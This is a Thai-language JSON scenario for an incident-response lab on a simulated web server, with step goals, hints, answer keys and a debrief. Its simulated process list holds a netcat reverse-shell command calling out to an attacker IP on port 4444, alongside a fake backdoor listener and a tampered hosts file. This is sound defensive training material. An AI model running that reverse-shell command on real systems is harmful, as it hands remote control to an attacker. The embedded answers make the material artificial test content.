@@ -1,0 +1,746 @@
+{
+ "id": "A3-L01",
+ "module": "A3",
+ "level": "กลาง",
+ "minutes": 35,
+ "learner": "somchai",
+ "title": "ระบบแจ้งเตือน: เซิร์ฟเวอร์ต่อออกไปพอร์ต 4444",
+ "story": "IDS ของบริษัทแจ้งว่า shop-server (10.0.0.15) เปิดการเชื่อมต่อขาออกไปยังพอร์ตแปลกๆ ตอนตี 3 คุณต้องใช้ความรู้เครือข่ายหาว่าเชื่อมไปไหน ใครเปิด มี backdoor รอรับคำสั่งหรือไม่ DNS/hosts ถูกแก้ไหม แล้วตัดการเชื่อมต่อ ชื่อผู้ใช้คือบัญชีเว็บแอปของคุณ รหัสผ่านเซิร์ฟเวอร์ Admin#2026 (อยู่กลุ่ม sudo และ adm) IP ในโจทย์เป็นช่วงตัวอย่าง ไม่ใช่เครื่องจริง",
+ "host": "shop-server",
+ "login": true,
+ "uptime": "1 day,  1:26",
+ "nextPid": 7000,
+ "groups": {
+  "somchai": 1000,
+  "sudo": 27,
+  "adm": 4,
+  "www-data": 33,
+  "syslog": 110,
+  "mysql": 112
+ },
+ "users": {
+  "somchai": {
+   "uid": 1000,
+   "primary": "somchai",
+   "groups": [
+    "sudo",
+    "adm"
+   ],
+   "home": "/home/somchai"
+  },
+  "www-data": {
+   "uid": 33,
+   "primary": "www-data",
+   "groups": [],
+   "home": "/var/www"
+  },
+  "syslog": {
+   "uid": 104,
+   "primary": "syslog",
+   "groups": [
+    "adm"
+   ],
+   "home": "/home/syslog"
+  },
+  "mysql": {
+   "uid": 106,
+   "primary": "mysql",
+   "groups": [],
+   "home": "/nonexistent"
+  }
+ },
+ "passwords": {
+  "somchai": "Admin#2026",
+  "root": "not-given"
+ },
+ "start": {
+  "user": "somchai",
+  "cwd": "/home/somchai"
+ },
+ "files": [
+  {
+   "path": "/etc/passwd",
+   "owner": "root",
+   "mode": "644",
+   "content": "root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nsyslog:x:104:110::/home/syslog:/usr/sbin/nologin\nmysql:x:106:112:MySQL Server:/nonexistent:/bin/false\nsomchai:x:1000:1000:Somchai:/home/somchai:/bin/bash\n"
+  },
+  {
+   "path": "/home/somchai",
+   "type": "d",
+   "owner": "somchai",
+   "mode": "750"
+  },
+  {
+   "path": "/tmp",
+   "type": "d",
+   "owner": "root",
+   "mode": "1777"
+  },
+  {
+   "path": "/root",
+   "type": "d",
+   "owner": "root",
+   "mode": "700"
+  },
+  {
+   "path": "/etc/hosts",
+   "owner": "root",
+   "mode": "644",
+   "content": "127.0.0.1 localhost\n10.0.0.15 shop-server\n198.51.100.99 updates.shop.example.test\n"
+  },
+  {
+   "path": "/etc/resolv.conf",
+   "owner": "root",
+   "mode": "644",
+   "content": "nameserver 127.0.0.53\noptions edns0\n"
+  },
+  {
+   "path": "/dev/shm",
+   "type": "d",
+   "owner": "root",
+   "mode": "1777"
+  },
+  {
+   "path": "/dev/shm/.k",
+   "type": "d",
+   "owner": "www-data",
+   "mode": "755"
+  },
+  {
+   "path": "/dev/shm/.k/nc",
+   "owner": "www-data",
+   "mode": "755",
+   "content": "(ไบนารีจำลอง netcat)\n"
+  },
+  {
+   "path": "/var/tmp",
+   "type": "d",
+   "owner": "root",
+   "mode": "1777"
+  },
+  {
+   "path": "/var/tmp/.s.py",
+   "owner": "www-data",
+   "mode": "644",
+   "content": "# backdoor listener (จำลอง)\n"
+  },
+  {
+   "path": "/var/log/auth.log",
+   "owner": "root",
+   "group": "adm",
+   "mode": "640",
+   "content": "Dec  5 08:02:11 shop-server sshd[812]: Accepted publickey for somchai from 10.0.0.12 port 51234 ssh2: ED25519 SHA256:3qZx\nDec  5 08:02:11 shop-server systemd-logind[640]: New session 3 of user somchai.\nDec  5 09:15:40 shop-server sudo:   somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\nDec  5 11:47:03 shop-server sshd[1290]: Failed password for invalid user admin from 198.51.100.23 port 40122 ssh2\nDec  5 11:47:05 shop-server sshd[1290]: Failed password for invalid user admin from 198.51.100.23 port 40122 ssh2\nDec  5 11:47:09 shop-server sshd[1292]: Failed password for invalid user test from 198.51.100.23 port 40130 ssh2\nDec  5 11:47:14 shop-server sshd[1294]: Failed password for root from 198.51.100.23 port 40144 ssh2\nDec  5 11:47:20 shop-server sshd[1296]: Failed password for root from 198.51.100.23 port 40152 ssh2\nDec  5 12:00:01 shop-server CRON[1331]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nDec  5 12:00:01 shop-server CRON[1331]: pam_unix(cron:session): session closed for user root\nDec  5 13:20:44 shop-server sshd[1402]: Accepted publickey for somchai from 10.0.0.12 port 51877 ssh2: ED25519 SHA256:3qZx\n"
+  },
+  {
+   "path": "/var/log/syslog",
+   "owner": "root",
+   "group": "adm",
+   "mode": "640",
+   "content": "Dec  5 07:58:02 shop-server systemd[1]: Started Daily apt download activities.\nDec  5 08:00:01 shop-server systemd[1]: Starting Rotate log files...\nDec  5 08:00:02 shop-server systemd[1]: logrotate.service: Deactivated successfully.\nDec  5 11:47:25 shop-server kernel: [ 4382.1] audit: type=1100 msg=audit(1764910045.1:77): pid=1296 uid=0 auid=4294967295 msg='op=PAM:authentication acct=\"root\" exe=\"/usr/sbin/sshd\" res=failed'\nDec  5 12:30:10 shop-server systemd[1]: Started Session 5 of User somchai.\n"
+  }
+ ],
+ "processes": [
+  {
+   "pid": 1,
+   "user": "root",
+   "cmd": "/sbin/init splash",
+   "cpu": 0,
+   "mem": 0.3,
+   "ppid": 0,
+   "stat": "Ss",
+   "start": "Dec04",
+   "time": "0:12"
+  },
+  {
+   "pid": 1110,
+   "user": "root",
+   "cmd": "sshd: /usr/sbin/sshd -D [listener]",
+   "cpu": 0.0,
+   "mem": 0.1,
+   "ppid": 1,
+   "stat": "Ss",
+   "unit": "ssh"
+  },
+  {
+   "pid": 1130,
+   "user": "syslog",
+   "cmd": "/usr/sbin/rsyslogd -n -iNONE",
+   "cpu": 0.0,
+   "mem": 0.1,
+   "ppid": 1,
+   "stat": "Ssl",
+   "unit": "rsyslog"
+  },
+  {
+   "pid": 1201,
+   "user": "root",
+   "cmd": "nginx: master process /usr/sbin/nginx -g daemon on; master_process on;",
+   "cpu": 0.0,
+   "mem": 0.1,
+   "ppid": 1,
+   "stat": "Ss",
+   "unit": "nginx"
+  },
+  {
+   "pid": 1202,
+   "user": "www-data",
+   "cmd": "nginx: worker process",
+   "cpu": 0.3,
+   "mem": 0.2,
+   "ppid": 1201,
+   "stat": "S",
+   "unit": "nginx"
+  },
+  {
+   "pid": 1350,
+   "user": "mysql",
+   "cmd": "/usr/sbin/mysqld",
+   "cpu": 1.2,
+   "mem": 9.8,
+   "ppid": 1,
+   "stat": "Ssl",
+   "unit": "mysql"
+  },
+  {
+   "pid": 5230,
+   "user": "www-data",
+   "cmd": "/dev/shm/.k/nc -e /bin/bash 198.51.100.99 4444",
+   "cpu": 0.0,
+   "mem": 0.0,
+   "ppid": 1202,
+   "stat": "S",
+   "start": "03:12"
+  },
+  {
+   "pid": 5301,
+   "user": "www-data",
+   "cmd": "python3 /var/tmp/.s.py --listen 31337",
+   "cpu": 0.1,
+   "mem": 0.4,
+   "ppid": 1202,
+   "stat": "S",
+   "start": "03:13"
+  }
+ ],
+ "services": [
+  {
+   "name": "ssh",
+   "desc": "OpenBSD Secure Shell server",
+   "file": "/usr/lib/systemd/system/ssh.service",
+   "enabled": true,
+   "active": true,
+   "pid": 1110,
+   "restart": false,
+   "proc": {
+    "user": "root",
+    "cmd": "sshd: /usr/sbin/sshd -D [listener]",
+    "cpu": 0,
+    "mem": 0.1,
+    "stat": "Ss"
+   }
+  },
+  {
+   "name": "rsyslog",
+   "desc": "System Logging Service",
+   "file": "/usr/lib/systemd/system/rsyslog.service",
+   "enabled": true,
+   "active": true,
+   "pid": 1130,
+   "restart": false,
+   "proc": {
+    "user": "syslog",
+    "cmd": "/usr/sbin/rsyslogd -n -iNONE",
+    "cpu": 0.1,
+    "mem": 0.1,
+    "stat": "Ssl"
+   }
+  },
+  {
+   "name": "nginx",
+   "desc": "A high performance web server and a reverse proxy server",
+   "file": "/usr/lib/systemd/system/nginx.service",
+   "enabled": true,
+   "active": true,
+   "pid": 1201,
+   "restart": false,
+   "proc": {
+    "user": "root",
+    "cmd": "nginx: master process /usr/sbin/nginx -g daemon on; master_process on;",
+    "cpu": 0,
+    "mem": 0.1,
+    "stat": "Ss"
+   }
+  },
+  {
+   "name": "mysql",
+   "desc": "MySQL Community Server",
+   "file": "/usr/lib/systemd/system/mysql.service",
+   "enabled": true,
+   "active": true,
+   "pid": 1350,
+   "restart": false,
+   "proc": {
+    "user": "mysql",
+    "cmd": "/usr/sbin/mysqld",
+    "cpu": 4.2,
+    "mem": 9.8,
+    "stat": "Ssl"
+   }
+  }
+ ],
+ "journal": [],
+ "packages": [],
+ "upgradable": [],
+ "crontabs": {},
+ "disks": [
+  {
+   "dev": "/dev/sda2",
+   "size": "50G",
+   "used": "21G",
+   "avail": "27G",
+   "pct": "44%",
+   "mount": "/"
+  },
+  {
+   "dev": "tmpfs",
+   "size": "3.9G",
+   "used": "1.1M",
+   "avail": "3.9G",
+   "pct": "1%",
+   "mount": "/dev/shm"
+  }
+ ],
+ "mounts": [
+  "/dev/sda2 on / type ext4 (rw,relatime)",
+  "tmpfs on /dev/shm type tmpfs (rw,nosuid,nodev)",
+  "/dev/sda1 on /boot type ext4 (rw,relatime)"
+ ],
+ "who": [
+  "somchai pts/0        2026-12-06 09:12 (192.168.1.20)"
+ ],
+ "last": [
+  "somchai  pts/0        192.168.1.20     Sat Dec  6 09:12   still logged in",
+  "reboot   system boot  6.8.0-45-generic Fri Dec  4 08:15   still running"
+ ],
+ "goals": [
+  {
+   "id": "g0",
+   "text": "login เข้าเซิร์ฟเวอร์ (รหัสผ่าน Admin#2026)",
+   "check": {
+    "type": "loggedIn"
+   },
+   "hints": [
+    "พิมพ์ชื่อบัญชีของคุณที่ login:",
+    "รหัสผ่าน Admin#2026",
+    "ชื่อ = ชื่อที่คุณ login เว็บแอป"
+   ]
+  },
+  {
+   "id": "q1",
+   "text": "คำถาม: IP address ของ eth0 บนเครื่องนี้คืออะไร",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "10.0.0.15"
+    ]
+   },
+   "hints": [
+    "ip addr หรือ ip -br a",
+    "ดูบรรทัด inet ของ eth0",
+    "10.0.0.xx"
+   ]
+  },
+  {
+   "id": "q2",
+   "text": "คำถาม: เครือข่ายของเครื่องนี้ (CIDR) ใหญ่แค่ไหน — มีกี่ที่อยู่ใช้งานได้จริงในซับเน็ต /24 (ตอบเป็นตัวเลข)",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "254"
+    ]
+   },
+   "hints": [
+    "/24 คือ 24 บิตเป็น network เหลือ 8 บิต host",
+    "2^8 = 256",
+    "ลบ network address กับ broadcast ออก 2"
+   ]
+  },
+  {
+   "id": "g1",
+   "text": "ดูซ็อกเก็ตทั้งหมดพร้อมชื่อโปรเซส (ss -tunap) — ต้องใช้ sudo ถึงจะเห็นของทุกคน",
+   "check": {
+    "type": "ran",
+    "re": "^sudo\\s+ss\\s+(-[a-z]*p[a-z]*|-[a-z]+\\s+-p)"
+   },
+   "hints": [
+    "ss ใช้ -t TCP -u UDP -n ตัวเลข -a ทั้งหมด -p โปรเซส",
+    "ถ้าไม่ใช้ sudo คอลัมน์ Process ของคนอื่นจะว่าง",
+    "sudo ss -tunap"
+   ]
+  },
+  {
+   "id": "q3",
+   "text": "คำถาม: การเชื่อมต่อขาออกไปปลายทาง IP อะไร (ที่พอร์ต 4444)",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "198.51.100.99"
+    ]
+   },
+   "hints": [
+    "ดูแถว ESTAB ที่ Peer Address เป็นพอร์ต 4444",
+    "คอลัมน์ Peer Address:Port",
+    "198.51.100.xx"
+   ]
+  },
+  {
+   "id": "q4",
+   "text": "คำถาม: PID ของโปรเซสที่เปิดการเชื่อมต่อนั้นคือเลขอะไร",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "5230"
+    ]
+   },
+   "hints": [
+    "ดูคอลัมน์ Process ท้ายบรรทัด pid=...",
+    "ต้องใช้ sudo ถึงจะเห็น",
+    "เลข 4 หลัก ขึ้นต้น 52"
+   ]
+  },
+  {
+   "id": "q5",
+   "text": "คำถาม: มีพอร์ตไหนที่ LISTEN บน 0.0.0.0 ซึ่งไม่ควรมี (ไม่ใช่ 22/80)",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "31337"
+    ]
+   },
+   "hints": [
+    "sudo ss -tlnp แสดงเฉพาะที่รอรับ",
+    "มีพอร์ต 22 80 และอีกอัน",
+    "พอร์ตสูงๆ ตัวเลขฮาเกอร์ 1337"
+   ]
+  },
+  {
+   "id": "g2",
+   "text": "จับแพ็กเก็ตดูการสื่อสารกับ IP นั้น (sudo tcpdump -n -c 5 host IP) — อ่านว่ามีคำสั่งอะไรถูกส่ง",
+   "check": {
+    "type": "ran",
+    "re": "^sudo\\s+tcpdump\\s.*host\\s+198\\.51\\.100\\.99"
+   },
+   "hints": [
+    "tcpdump ต้อง root",
+    "กรองด้วย host หรือ port",
+    "sudo tcpdump -n -c 6 host 198.51.100.99"
+   ]
+  },
+  {
+   "id": "g3",
+   "text": "ตัดการเชื่อมต่อ: ปิดโปรเซสของการเชื่อมต่อขาออก (nc)",
+   "check": {
+    "type": "procGone",
+    "name": "nc -e"
+   },
+   "hints": [
+    "โปรเซสเป็นของ www-data ต้อง sudo",
+    "kill PID (จากข้อ q4)",
+    "sudo kill 5230"
+   ]
+  },
+  {
+   "id": "g4",
+   "text": "ปิด backdoor ที่รอรับ (พอร์ต 31337)",
+   "check": {
+    "type": "procGone",
+    "name": ".s.py"
+   },
+   "hints": [
+    "หา PID จาก ss -tlnp หรือ ps aux | grep .s.py",
+    "sudo kill PID",
+    "sudo kill 5301"
+   ]
+  },
+  {
+   "id": "q6",
+   "text": "คำถาม: dig updates.shop.example.test ตอบ IP อะไร (DNS จริง)",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "203.0.113.10"
+    ]
+   },
+   "hints": [
+    "dig ชื่อ +short",
+    "dig ถามเซิร์ฟเวอร์ DNS โดยตรง ไม่ดู /etc/hosts",
+    "203.0.113.xx"
+   ]
+  },
+  {
+   "id": "q7",
+   "text": "คำถาม: ping updates.shop.example.test ไปที่ IP อะไร (ต่างจาก dig? ลองดู)",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "198.51.100.99"
+    ]
+   },
+   "hints": [
+    "ping -c 1 ชื่อ",
+    "ถ้าต่างจาก dig แปลว่ามีอะไรแก้ชื่อก่อน DNS",
+    "ดู /etc/hosts"
+   ]
+  },
+  {
+   "id": "g5",
+   "text": "แก้ /etc/hosts: เอาบรรทัดที่ชี้ updates.shop.example.test ไป 198.51.100.99 ออก",
+   "check": {
+    "type": "noText",
+    "path": "/etc/hosts",
+    "text": "198.51.100.99"
+   },
+   "hints": [
+    "ไม่มีตัวแก้ไข ใช้ grep -v สร้างไฟล์ใหม่",
+    "grep -v 198.51.100.99 /etc/hosts > /tmp/h",
+    "sudo cp /tmp/h /etc/hosts"
+   ]
+  },
+  {
+   "id": "g6",
+   "text": "บล็อกขาออกไป IP นั้นด้วย firewall (ufw: เพิ่มกฎ แล้วเปิดใช้งาน ufw enable)",
+   "check": {
+    "type": "fwBlocks",
+    "ip": "198.51.100.99"
+   },
+   "hints": [
+    "ufw ต้อง sudo และกฎมีผลเมื่อ ufw เปิดใช้งานแล้วเท่านั้น (ufw status ดูได้)",
+    "รูปแบบ: ufw deny out to IP แล้ว ufw enable",
+    "sudo ufw deny out to 198.51.100.99 && sudo ufw enable (รันทีละคำสั่ง)"
+   ]
+  },
+  {
+   "id": "g7",
+   "text": "ยืนยันว่า curl ไปชื่อนั้นตอนนี้ได้ของจริง (ไม่ใช่ไฟล์ตัวติดตั้ง) และ socket หายไป",
+   "check": {
+    "type": "ranSeq",
+    "res": [
+     "^(sudo\\s+)?(cp|tee)\\s.*hosts",
+     "^curl\\s"
+    ]
+   },
+   "hints": [
+    "หลังแก้ hosts ให้ curl -I http://updates.shop.example.test/",
+    "ดู Server และเนื้อหา",
+    "เนื้อหาควรเป็น update-feed ของจริง"
+   ]
+  }
+ ],
+ "debrief": "สรุป: ผู้โจมตีที่ได้ shell ผ่านเว็บ (www-data) วางเครื่องมือใน /dev/shm และ /var/tmp (ที่ที่ใครก็เขียนได้) เปิด reverse shell ออกไปยัง 198.51.100.99:4444 (ขาออก ผ่านไฟร์วอลล์ที่ไม่ได้จำกัด egress) เปิดพอร์ต 31337 รอรับ backdoor และแก้ /etc/hosts ให้ชื่อบริการอัปเดตชี้ไปเซิร์ฟเวอร์ของตน (dig เห็น IP จริง ping เห็น IP ปลอม เพราะ hosts ถูกอ่านก่อน DNS) บทเรียน: (1) ss -p เชื่อมพอร์ตกับโปรเซส (2) ตรวจ listening ที่ไม่ควรมีและ ESTAB ขาออกพอร์ตแปลก (3) เทียบ DNS กับ hosts (4) จำกัด egress ด้วย firewall (5) tcpdump เก็บหลักฐานก่อนตัด รายงาน: ไทม์ไลน์ (03:12 เริ่มเชื่อมต่อ, คำสั่ง id/uname แรกจากผู้โจมตี), IOC (198.51.100.99:4444, 31337, /dev/shm/.k/nc, /var/tmp/.s.py), การตอบสนอง, สิ่งที่ต้องตามต่อ (หา web shell ต้นทาง, ตรวจ DB, หมุนรหัสผ่าน)",
+ "net": {
+  "ifaces": [
+   {
+    "name": "lo",
+    "mac": "00:00:00:00:00:00",
+    "ip": "127.0.0.1",
+    "cidr": 8,
+    "state": "UNKNOWN"
+   },
+   {
+    "name": "eth0",
+    "mac": "52:54:00:ab:12:34",
+    "ip": "10.0.0.15",
+    "cidr": 24,
+    "state": "UP"
+   }
+  ],
+  "routes": [
+   "default via 10.0.0.1 dev eth0 proto dhcp",
+   "10.0.0.0/24 dev eth0 proto kernel scope link src 10.0.0.15"
+  ],
+  "neigh": [
+   "10.0.0.1 dev eth0 lladdr 52:54:00:00:00:01 REACHABLE",
+   "10.0.0.22 dev eth0 lladdr 52:54:00:cc:de:22 STALE"
+  ],
+  "resolver": "10.0.0.1",
+  "sockets": [
+   {
+    "proto": "tcp",
+    "state": "LISTEN",
+    "local": "0.0.0.0:22",
+    "remote": null,
+    "pid": 1110
+   },
+   {
+    "proto": "tcp",
+    "state": "LISTEN",
+    "local": "0.0.0.0:80",
+    "remote": null,
+    "pid": 1201
+   },
+   {
+    "proto": "tcp",
+    "state": "LISTEN",
+    "local": "127.0.0.1:3306",
+    "remote": null,
+    "pid": 1350
+   },
+   {
+    "proto": "tcp",
+    "state": "LISTEN",
+    "local": "0.0.0.0:31337",
+    "remote": null,
+    "pid": 5301
+   },
+   {
+    "proto": "tcp",
+    "state": "ESTAB",
+    "local": "10.0.0.15:41822",
+    "remote": "198.51.100.99:4444",
+    "pid": 5230
+   },
+   {
+    "proto": "tcp",
+    "state": "ESTAB",
+    "local": "10.0.0.15:22",
+    "remote": "192.168.1.20:51222",
+    "pid": 1110
+   },
+   {
+    "proto": "tcp",
+    "state": "ESTAB",
+    "local": "10.0.0.15:80",
+    "remote": "203.0.113.77:50122",
+    "pid": 1202
+   },
+   {
+    "proto": "udp",
+    "state": "UNCONN",
+    "local": "127.0.0.53:53",
+    "remote": null,
+    "pid": null
+   }
+  ],
+  "dns": {
+   "updates.shop.example.test": {
+    "A": [
+     "203.0.113.10"
+    ],
+    "TXT": [
+     "v=spf1 -all"
+    ]
+   },
+   "shop.example.test": {
+    "A": [
+     "203.0.113.5"
+    ],
+    "MX": [
+     "10 mail.shop.example.test."
+    ]
+   }
+  },
+  "http": {
+   "198.51.100.99/": {
+    "status": "200 OK",
+    "headers": {
+     "Server": "SimpleHTTP/0.6 Python/3.11",
+     "Content-Type": "application/octet-stream"
+    },
+    "body": "#!/bin/sh\\n# payload จำลอง: ตัวติดตั้งมัลแวร์"
+   },
+   "203.0.113.10/": {
+    "status": "200 OK",
+    "headers": {
+     "Server": "nginx",
+     "Content-Type": "text/plain"
+    },
+    "body": "update-feed v2 (ของจริง)"
+   },
+   "203.0.113.5/": {
+    "status": "200 OK",
+    "headers": {
+     "Server": "nginx",
+     "X-Frame-Options": "DENY"
+    },
+    "body": "<h1>Shop</h1>"
+   }
+  },
+  "reach": {
+   "198.51.100.99": 182.0,
+   "203.0.113.10": 12.5,
+   "203.0.113.5": 11.8,
+   "10.0.0.1": 0.4,
+   "8.8.8.8": 9.9
+  },
+  "trace": {
+   "203.0.113.10": [
+    "10.0.0.1  0.4 ms",
+    "172.16.0.1  3.1 ms",
+    "203.0.113.1  11.9 ms",
+    "203.0.113.10  12.5 ms"
+   ],
+   "198.51.100.99": [
+    "10.0.0.1  0.4 ms",
+    "172.16.0.1  3.2 ms",
+    "* * *",
+    "198.51.100.99  182.0 ms"
+   ]
+  },
+  "pcap": [
+   {
+    "t": "03:12:09.114",
+    "src": "10.0.0.15",
+    "sport": 41822,
+    "dst": "198.51.100.99",
+    "dport": 4444,
+    "proto": "tcp",
+    "info": "Flags [S], seq 1180022, win 64240, length 0"
+   },
+   {
+    "t": "03:12:09.296",
+    "src": "198.51.100.99",
+    "sport": 4444,
+    "dst": "10.0.0.15",
+    "dport": 41822,
+    "proto": "tcp",
+    "info": "Flags [S.], seq 7712, ack 1180023, length 0"
+   },
+   {
+    "t": "03:12:09.296",
+    "src": "10.0.0.15",
+    "sport": 41822,
+    "dst": "198.51.100.99",
+    "dport": 4444,
+    "proto": "tcp",
+    "info": "Flags [.], ack 1, length 0"
+   },
+   {
+    "t": "03:12:11.400",
+    "src": "198.51.100.99",
+    "sport": 4444,
+    "dst": "10.0.0.15",
+    "dport": 41822,
+    "proto": "tcp",
+    "info": "Flags [P.], length 12: id; uname -a"
+   },
+   {
+    "t": "03:12:11.581",
+    "src": "10.0.0.15",
+    "sport": 41822,
+    "dst": "198.51.100.99",
+    "dport": 4444,
+    "proto": "tcp",
+    "info": "Flags [P.], length 98: uid=33(www-data) gid=33(www-data)"
+   },
+   {
+    "t": "03:12:30.002",
+    "src": "203.0.113.77",
+    "sport": 50122,
+    "dst": "10.0.0.15",
+    "dport": 80,
+    "proto": "tcp",
+    "info": "Flags [P.], length 220: GET /index.html HTTP/1.1"
+   }
+  ]
+ }
+}
